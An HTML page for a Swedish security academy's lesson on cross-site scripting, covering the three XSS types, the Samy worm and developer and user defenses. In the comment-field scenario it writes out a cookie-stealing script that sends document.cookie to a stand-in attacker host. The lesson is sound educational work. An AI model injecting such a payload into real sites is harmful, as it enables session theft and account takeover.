@@ -1,0 +1,263 @@
+<!DOCTYPE html>
+<html lang="sv">
+<head>
+<link rel="icon" type="image/svg+xml" href="/favicon.svg">
+<link rel="apple-touch-icon" href="/favicon.svg">
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Lektion 24 | Vad är XSS? | Säkerkoll Akademi</title>
+<meta name="description" content="XSS = Cross-Site Scripting. När en angripare kan köra sin egen JavaScript inne i din browser, från en sajt du litar på. Lär dig hela kedjan, konkret.">
+
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Fraunces:ital,opsz,wght@0,9..144,300;0,9..144,400;0,9..144,500;0,9..144,600;0,9..144,700;1,9..144,400;1,9..144,500&family=Geist:wght@300;400;500;600;700&family=Geist+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/akademi/assets/lesson.css">
+
+<style>
+.term { background: #0e1419; color: #d6d6d6; padding: 22px 26px; font-family: var(--mono); font-size: 0.9rem; line-height: 1.55; border-radius: 2px; margin: 22px 0; overflow-x: auto; border-left: 3px solid var(--accent); position: relative; }
+.term .prompt { color: var(--accent); user-select: none; }
+.term .comment { color: #6b7a8f; font-style: italic; }
+.term .out { color: #a8b0bc; }
+.term .danger { color: #d68b6e; }
+.term .ok { color: #6fb37f; }
+.term .blue { color: #8ab4d8; }
+.term pre { font-family: inherit; font-size: inherit; line-height: inherit; margin: 0; white-space: pre-wrap; }
+
+.scenario { background: var(--paper); border: 1px solid var(--line-strong); border-left: 3px solid var(--accent); padding: 26px 28px; margin: 22px 0; border-radius: 2px; position: relative; }
+.scenario::before { content: 'så här händer det'; position: absolute; top: -10px; left: 22px; background: var(--bg); font-family: var(--mono); font-size: 0.66rem; letter-spacing: 0.18em; text-transform: uppercase; color: var(--accent-deep); padding: 0 10px; }
+.scenario h3 { font-family: var(--serif); font-style: italic; font-size: 1.25rem; color: var(--ink); margin-bottom: 10px; }
+.scenario .steps { list-style: none; padding: 0; margin-top: 10px; counter-reset: step; }
+.scenario .steps li { padding: 10px 0 10px 38px; position: relative; color: var(--ink-soft); font-size: 0.96rem; border-bottom: 1px dashed var(--line); }
+.scenario .steps li:last-child { border-bottom: none; }
+.scenario .steps li::before { content: counter(step); counter-increment: step; position: absolute; left: 0; top: 10px; font-family: var(--mono); font-size: 0.72rem; width: 24px; height: 24px; border: 1px solid var(--accent); border-radius: 50%; display: flex; align-items: center; justify-content: center; color: var(--accent-deep); }
+
+.defense { background: rgba(78, 122, 94, 0.06); border: 1.5px solid var(--safe); padding: 20px 24px; margin: 22px 0; border-radius: 2px; position: relative; }
+.defense::before { content: 'försvar'; position: absolute; top: -10px; left: 22px; background: var(--bg); font-family: var(--mono); font-size: 0.66rem; letter-spacing: 0.18em; text-transform: uppercase; color: var(--safe-deep); padding: 0 10px; }
+.defense ul { margin: 6px 0; padding-left: 22px; }
+.defense ul li { margin-bottom: 6px; font-size: 0.96rem; color: var(--ink-soft); }
+.defense ul li strong { color: var(--ink); }
+
+.code { background: var(--bg-alt); padding: 14px 18px; font-family: var(--mono); font-size: 0.88rem; border-left: 2px solid var(--ink-soft); margin: 14px 0; color: var(--ink); border-radius: 2px; overflow-x: auto; }
+
+.locked-cta { margin-top: 60px; padding: 38px 36px; background: var(--bg-deep); border-top: 2px solid var(--ink); text-align: center; }
+.locked-cta h3 { font-size: 1.7rem; font-style: italic; margin-bottom: 12px; }
+.locked-cta p { color: var(--ink-soft); max-width: 50ch; margin: 0 auto 22px; }
+</style>
+  <link rel="stylesheet" href="/assets/nav.css">
+<link rel="stylesheet" href="/assets/theme.css">
+<link rel="stylesheet" href="/assets/ny.css">
+<script>try{var d=document.documentElement,l=localStorage,t=l.getItem('sk-theme');if(t==='dark'||(t==='system'&&matchMedia('(prefers-color-scheme: dark)').matches))d.setAttribute('data-theme','dark');var a=l.getItem('sk-accent');if(a)d.setAttribute('data-accent',a);var z=l.getItem('sk-text');if(z)d.setAttribute('data-text',z);if(l.getItem('sk-motion')==='reduce')d.setAttribute('data-motion','reduce')}catch(e){}</script>
+</head>
+<body>
+
+<div class="guides"></div>
+
+<nav class="top">
+  <div class="nav-inner">
+    <a href="/" class="logo"><span class="logo-mark"></span><span>Säkerkoll</span></a>
+    <button class="nav-toggle" id="nav-toggle" aria-label="Meny" aria-expanded="false"><span></span><span></span><span></span></button>
+    <div class="nav-links" id="nav-links">
+      <a href="/akademi">Akademi</a>
+      <a href="/community">Community</a>
+      <a href="/konvertera">Konvertera</a>
+      <a href="/#pro">Pro</a>
+      <div class="nav-dd" id="nav-dd">
+        <button type="button" class="nav-dd-btn" id="nav-dd-btn" aria-expanded="false" aria-haspopup="true">Verktyg <span class="dd-caret" aria-hidden="true">▾</span></button>
+        <div class="nav-dd-menu" id="nav-dd-menu">
+          <a href="/generator">Lösenordsgenerator</a>
+          <a href="/krypterad-lapp">Krypterad lapp</a>
+          <a href="/url-koll">URL-koll</a>
+          <a href="/quiz">Säkerhetsquiz</a>
+        </div>
+      </div>
+      <a href="/om">Om oss</a>
+      <a class="nav-login" id="nav-login" href="/akademi/logga-in">Logga in</a>
+    </div>
+  </div>
+</nav>
+
+<div class="account-strip" id="account-strip">
+  <div class="inner">
+    <div class="left"><span class="dot"></span><span id="acc-label">akademin körs anonymt, inget sparas</span><span class="progress" id="acc-progress"></span></div>
+    <div><a id="acc-action" href="/akademi/logga-in">skapa kontonummer →</a></div>
+  </div>
+</div>
+
+<section class="crumb">
+  <div class="container-narrow">
+    <div class="crumb-row">
+      <a href="/akademi">Akademin</a>
+      <span class="sep">/</span>
+      <span class="here">Lektion 24, XSS</span>
+    </div>
+  </div>
+</section>
+
+<section class="lesson-hero">
+  <div class="container-narrow">
+    <span class="eyebrow">lektion 24 · attacker</span>
+    <h1 style="margin-top:18px;">Vad är <em>XSS?</em></h1>
+    <p class="sub">XSS står för Cross-Site Scripting. Det handlar om att en angripare lurar in sin egen JavaScript på en sajt du litar på, så koden körs i <em>din</em> browser, som om den var en del av sajten. Och det räcker för att stjäla din inloggning.</p>
+  </div>
+</section>
+
+<article class="lesson-body track-pane on">
+  <div class="container-narrow">
+
+    <p class="lead">XSS är en av OWASP:s topp-10-buggar år efter år. Det är inte en attack mot servern, det är en attack mot dig, via sajten. Mekanismen är enkel när du ser den: en sajt tar emot din input och visar den åt andra användare, men glömmer att rensa bort kod från den.</p>
+
+    <h2><span class="section-num">01</span>Vad XSS egentligen är</h2>
+    <p>Tänk dig en sajt med en kommentarsfunktion. Du skriver en kommentar: "Bra inlägg!", och alla som besöker sidan ser den under inlägget.</p>
+
+    <p>Men vad händer om du skriver in det här istället?</p>
+
+    <div class="code">&lt;script&gt;alert('XSS!')&lt;/script&gt;</div>
+
+    <p>Om sajten visar din kommentar exakt som du skrev den så hamnar din JavaScript inne i HTML-koden. När en annan användare laddar sidan tolkar browsern det som vanlig JavaScript och kör det. En liten popup dyker upp som säger "XSS!".</p>
+
+    <p>Det är en ofarlig demo. Den riktiga attacken byter ut <code>alert()</code> mot kod som stjäl andras inloggningar.</p>
+
+    <h2><span class="section-num">02</span>Hur det faktiskt utnyttjas</h2>
+
+    <div class="scenario">
+      <h3>Cookie-stöld via kommentarsfält</h3>
+      <ol class="steps">
+        <li>Ett forum låter användare skriva kommentarer. När en kommentar visas är den oformaterad, sajten skriver bara ut texten rakt in i HTML.</li>
+        <li>Angriparen registrerar sig och skriver en kommentar med följande innehåll: <code>&lt;script&gt;fetch('https://angripare.se/?c=' + document.cookie)&lt;/script&gt;</code></li>
+        <li>Sajten sparar kommentaren och visar den på inläggssidan, precis som den ser ut.</li>
+        <li>När en inloggad användare läser inlägget körs koden i deras browser. <code>document.cookie</code> innehåller sessionscookien (den som bevisar att de är inloggade).</li>
+        <li>Cookien skickas till angriparens server. Hen kopierar in den i sin egen browser och är nu inloggad som offret.</li>
+        <li>För administratörer som råkar läsa kommentaren betyder det att angriparen får admin-rättigheter på forumet.</li>
+      </ol>
+    </div>
+
+    <p>Det här är inte ett tankeexperiment, det är hur stora säkerhetshändelser går till. MySpace 2005 (Samy-masken som infekterade en miljon profiler på 20 timmar), British Airways 2018, eBay flera gånger, alla XSS.</p>
+
+    <h2><span class="section-num">03</span>De tre typerna av XSS</h2>
+
+    <p><strong>Stored XSS</strong>: koden sparas i sajtens databas och visas för alla framtida besökare. Värst varianten. Exemplet ovan är stored.</p>
+
+    <p><strong>Reflected XSS</strong>: koden är i URL:en. Angriparen lurar dig att klicka på en länk:</p>
+    <div class="code">https://sajten.se/sok?q=&lt;script&gt;...stöl...&lt;/script&gt;</div>
+    <p>Om sajtens söksida visar "Du sökte på: <code>&lt;din input&gt;</code>" utan att rensa, körs koden för den som klickar. Vanligt phishing-trick.</p>
+
+    <p><strong>DOM-based XSS</strong>: koden körs aldrig på servern. JavaScript på sajten läser från URL eller localStorage och placerar texten i sidan utan rensning. Försvinner ofta inte ens i serverloggar.</p>
+
+    <h2><span class="section-num">04</span>Vad angriparen faktiskt kan göra</h2>
+    <p>När JavaScript körs i offrets browser har det samma rättigheter som sajtens egen kod:</p>
+    <ul>
+      <li><strong>Stjäla cookies</strong>: kapa inloggningen</li>
+      <li><strong>Logga tangenttryckningar</strong>: fånga lösenord när användaren skriver in dem</li>
+      <li><strong>Skicka requests i användarens namn</strong>: köpa saker, posta inlägg, ändra inställningar, allt som användaren själv kan göra</li>
+      <li><strong>Ändra sidans innehåll</strong>: fejka en login-prompt som verkar komma från sajten</li>
+      <li><strong>Kryptominer</strong>: köra Bitcoin-mining i offrets browser så länge fliken är öppen</li>
+      <li><strong>Sprida sig</strong>: om sajten har en "skicka meddelande"-funktion kan koden skicka XSS-länken till alla användarens kontakter</li>
+    </ul>
+
+    <h2><span class="section-num">05</span>Den klassiska Samy-masken</h2>
+    <p>Oktober 2005. En 19-åring vid namn Samy Kamkar postade ett kort skript som "favorit-musik" på MySpace. Skriptet:</p>
+    <ol>
+      <li>Lade till "samy" som en vän på alla som besökte hans profil</li>
+      <li>Kopierade sig själv till offrets profil</li>
+      <li>Vilket gjorde att alla som besökte <em>deras</em> profil också blev infekterade</li>
+    </ol>
+    <p>På 20 timmar hade Samy en miljon vänner. MySpace stängde sajten. Samy åtalades och dömdes till samhällstjänst, böter och 3 års förbud att röra datorer.</p>
+
+    <p>Hela attacken var möjlig för att MySpace inte filtrerade bort JavaScript ur "favorit-musik"-fältet. Ett enkelt fall av stored XSS.</p>
+
+    <h2><span class="section-num">06</span>Försvar, för dig som utvecklare</h2>
+
+    <div class="defense">
+      <ul>
+        <li><strong>Escapa all output.</strong> När du visar användarinput, gör om <code>&lt;</code> till <code>&amp;lt;</code> och <code>&gt;</code> till <code>&amp;gt;</code>. Då blir <code>&lt;script&gt;</code> bara text, inte exekverbar kod. Alla moderna ramverk (React, Vue, Svelte, Django, Rails) gör det automatiskt.</li>
+        <li><strong>Använd Content Security Policy (CSP).</strong> En HTTP-header där du listar var JavaScript får komma från. <code>script-src 'self'</code> = bara från din egen domän, inte från inline-script. Stoppar de flesta XSS även om du missat någon escape.</li>
+        <li><strong>HttpOnly cookies.</strong> Sätt <code>HttpOnly</code> på sessions-cookien. Då kan JavaScript inte läsa den, angriparen får tag i den ändå, men inte enkelt.</li>
+        <li><strong>SameSite cookies.</strong> Sätt <code>SameSite=Strict</code> eller <code>SameSite=Lax</code>. Då skickas cookien inte från andra domäner, vilket bryter flera attack-kedjor.</li>
+        <li><strong>Använd <code>innerText</code> istället för <code>innerHTML</code></strong> i JavaScript när du sätter användarinput. <code>innerText</code> tolkar aldrig HTML.</li>
+        <li><strong>Validera input på serversidan.</strong> Klient-validering är bra för UX men kringgås trivialt, angriparen skickar bara request direkt utan din formulär.</li>
+      </ul>
+    </div>
+
+    <h2><span class="section-num">07</span>Försvar, för dig som användare</h2>
+    <ul>
+      <li><strong>Du kan inte göra mycket åt XSS på sajter du besöker</strong>: det är sajtens jobb att skydda dig</li>
+      <li><strong>Klicka inte på misstänkta länkar</strong>: speciellt sådana med konstiga parametrar (<code>?q=&lt;script...</code>)</li>
+      <li><strong>Logga ut från känsliga sajter</strong> när du är klar, om sessions-cookien inte finns, finns inget att stjäla</li>
+      <li><strong>Använd 2FA</strong>: även med kapad cookie kan en angripare behöva 2FA för känsliga operationer</li>
+      <li><strong>Browser-uppdateringar</strong> innehåller ofta förbättrat XSS-skydd. Håll Chrome/Firefox uppdaterade.</li>
+    </ul>
+
+    <h2><span class="section-num">08</span>Vad du lärt dig</h2>
+    <ul>
+      <li>XSS = angriparen kör JavaScript i offrets browser, via en sajt offret litar på</li>
+      <li>Tre typer: stored (i databasen), reflected (i URL), DOM-based (i klient-JS)</li>
+      <li>Konkret skada: cookie-stöld, kapad session, fejk-prompts, kontoövertag</li>
+      <li>Försvar (utvecklare): escapa output, CSP, HttpOnly cookies, SameSite</li>
+      <li>Försvar (användare): vakta länkar, 2FA, browser-uppdateringar</li>
+    </ul>
+
+    <h2><span class="section-num">09</span>Vill du testa själv?</h2>
+    <p>Bästa lagliga övningen för XSS är OWASP Juice Shop, en avsiktligt sårbar webbapp full av XSS-utmaningar:</p>
+    <div class="term">
+      <pre><span class="comment"># kör i Docker</span>
+<span class="prompt">$</span> docker run --rm -p 3000:3000 bkimminich/juice-shop
+
+<span class="comment"># öppna i browser</span>
+<span class="prompt">$</span> open http://localhost:3000</pre>
+    </div>
+    <p>Eller online: <code>portswigger.net/web-security</code>, gratis labb-utmaningar för XSS och allt annat inom webbsäkerhet, från PortSwigger (folket bakom Burp Suite).</p>
+
+  </div>
+</article>
+
+<section>
+  <div class="container-narrow">
+    <div class="locked-cta">
+      <h3>Du har nu sett <em>fem nya attacktyper</em>.</h3>
+      <p>Du har klarat akademins sista nivå, verktygen och hoten är genomgångna. Fortsätt öva, läs källkod, sätt upp egna labb. Cybersäkerhet är ett ämne man bara lär sig genom att göra.</p>
+      <a class="btn" href="/akademi">
+        Tillbaka till akademin
+        <span class="arrow">→</span>
+      </a>
+    </div>
+  </div>
+</section>
+
+<footer class="fot">
+  <div class="wrap-fot">
+    <div class="fot-grid">
+      <div>
+        <a href="/" class="logo"><span class="logo-mark"></span>Säkerkoll</a>
+        <p>Säkerhetsverktyg för vanligt folk. Utan reklam, utan spårare, utan konton du inte bett om.</p>
+      </div>
+      <div><h4>Verktyg</h4><ul>
+        <li><a class="nav-link" href="/">Lösenordskoll</a></li>
+        <li><a class="nav-link" href="/konvertera">Konvertera filer</a></li>
+        <li><a class="nav-link" href="/krypterad-lapp">Krypterad lapp</a></li>
+        <li><a class="nav-link" href="/url-koll">URL-koll</a></li>
+      </ul></div>
+      <div><h4>Lär dig</h4><ul>
+        <li><a class="nav-link" href="/#lar-dig">Akademin</a></li>
+        <li><a class="nav-link" href="/community">Communityt</a></li>
+        <li><a class="nav-link" href="/quiz">Säkerhetsquiz</a></li>
+      </ul></div>
+      <div><h4>Säkerkoll</h4><ul>
+        <li><a class="nav-link" href="/#pro">Pro</a></li>
+        <li><a class="nav-link" href="/om">Om oss</a></li>
+        <li><a class="nav-link" href="/integritet">Integritet</a></li>
+      </ul></div>
+    </div>
+    <div class="fot-rad">
+      <span>Byggd i Sverige. Din data stannar hos dig.</span>
+      <span>Webb av <a class="nav-link" href="https://skribia.com">Skribia</a></span>
+    </div>
+  </div>
+</footer>
+
+<script src="/akademi/assets/auth.js"></script>
+<script src="/akademi/assets/lesson.js"></script>
+<script>SakerkollLesson.init({});</script>
+<script defer src="/assets/pro-nav.js"></script>
+<script defer src="/assets/ny.js"></script>
+</body>
+</html>
